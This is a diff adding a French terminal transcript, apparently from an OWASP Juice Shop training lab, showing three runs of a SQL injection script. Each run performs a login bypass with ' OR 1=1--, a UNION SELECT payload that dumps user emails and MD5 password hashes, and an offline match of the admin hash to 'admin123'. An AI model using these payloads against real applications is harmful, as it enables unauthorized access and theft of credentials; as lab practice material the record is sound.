@@ -1,0 +1,68 @@
+# Transcript — VM srv-juice
+
+$ bash /root/projet/scripts/05-injection-sql.sh
+[2026-11-30 08:54:05 · 0.3s · code 0]
+=== 1. Contournement d’authentification ===
+  POST /rest/user/login · email « ' OR 1=1-- »
+  HTTP 200
+  JWT : {"id": 1, "email": "admin@juice-sh.op", "role": "admin", "password": "0192023a7bbd73250516f069df18b500"}
+
+=== 2. Extraction de la base par la recherche ===
+  recherche « zeste » : 0 résultat(s)
+  recherche injectée  : a')) UNION SELECT id,email,password,4,5,6,7,8,9,10 FROM Users--
+  lignes renvoyées    : 27
+  admin@juice-sh.op  0192023a7bbd73250516f069df18b500
+  jim@juice-sh.op  e541ca7ecf72b8d1286474fc613e5e45
+  bender@juice-sh.op  0c36e517e3fa95aabf1bbffc6744a4ef
+  bjoern.kimminich@gmail.com  6edd9d726cbdc873c539e41ae8757b8c
+  ciso@juice-sh.op  861917d5fa5f1172f931dc700d81a8fb
+
+=== 3. Empreinte des mots de passe ===
+  md5(« admin123 »)       : 0192023a7bbd73250516f069df18b500
+  hash lu pour admin     : 0192023a7bbd73250516f069df18b500
+  identiques : mot de passe retrouvé hors ligne
+
+$ bash /root/projet/scripts/05-injection-sql.sh
+[2026-11-30 09:05:47 · 0.3s · code 0]
+=== 1. Contournement d’authentification ===
+  POST /rest/user/login · email « ' OR 1=1-- »
+  HTTP 200
+  JWT : {"id": 1, "email": "admin@juice-sh.op", "role": "admin", "password": "0192023a7bbd73250516f069df18b500"}
+
+=== 2. Extraction de la base par la recherche ===
+  recherche « zeste » : 0 résultat(s)
+  recherche injectée  : a')) UNION SELECT id,email,password,4,5,6,7,8,9,10 FROM Users--
+  lignes renvoyées    : 34
+  admin@juice-sh.op  0192023a7bbd73250516f069df18b500
+  jim@juice-sh.op  e541ca7ecf72b8d1286474fc613e5e45
+  bender@juice-sh.op  0c36e517e3fa95aabf1bbffc6744a4ef
+  bjoern.kimminich@gmail.com  6edd9d726cbdc873c539e41ae8757b8c
+  ciso@juice-sh.op  861917d5fa5f1172f931dc700d81a8fb
+
+=== 3. Empreinte des mots de passe ===
+  md5(« admin123 »)       : 0192023a7bbd73250516f069df18b500
+  hash lu pour admin     : 0192023a7bbd73250516f069df18b500
+  identiques : mot de passe retrouvé hors ligne
+
+$ bash /root/projet/scripts/05-injection-sql.sh
+[2026-11-30 09:06:56 · 0.3s · code 0]
+=== 1. Contournement d’authentification ===
+  POST /rest/user/login · email « ' OR 1=1-- »
+  HTTP 200
+  JWT : {"id": 1, "email": "admin@juice-sh.op", "role": "admin", "password": "0192023a7bbd73250516f069df18b500"}
+
+=== 2. Extraction de la base par la recherche ===
+  recherche « zeste » : 0 résultat(s)
+  recherche injectée  : a')) UNION SELECT id,email,password,4,5,6,7,8,9,10 FROM Users--
+  lignes renvoyées    : 35
+  admin@juice-sh.op  0192023a7bbd73250516f069df18b500
+  jim@juice-sh.op  e541ca7ecf72b8d1286474fc613e5e45
+  bender@juice-sh.op  0c36e517e3fa95aabf1bbffc6744a4ef
+  bjoern.kimminich@gmail.com  6edd9d726cbdc873c539e41ae8757b8c
+  ciso@juice-sh.op  861917d5fa5f1172f931dc700d81a8fb
+
+=== 3. Empreinte des mots de passe ===
+  md5(« admin123 »)       : 0192023a7bbd73250516f069df18b500
+  hash lu pour admin     : 0192023a7bbd73250516f069df18b500
+  identiques : mot de passe retrouvé hors ligne
+
